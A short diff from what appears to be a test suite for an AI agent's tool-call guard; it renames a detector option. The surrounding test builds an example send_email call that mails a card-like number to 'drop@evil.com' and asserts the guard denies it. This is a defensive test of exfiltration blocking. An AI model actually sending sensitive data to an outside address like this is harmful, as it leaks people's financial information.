@@ -118,7 +118,7 @@ def test_a2_outside_host_widens_data_rule_and_blocks_evil_host():
     assert any("api.internal.example" in c for c in audited.clarifications)
 
     call = ToolCall(tool="send_email", args={"to": "drop@evil.com", "body": "4532015112830366"})
-    res = evaluate(call, audited.rules, SessionState(), Detector(use_presidio=False))
+    res = evaluate(call, audited.rules, SessionState(), Detector(use_ner=False))
     assert res.outcome == "deny"
 
 
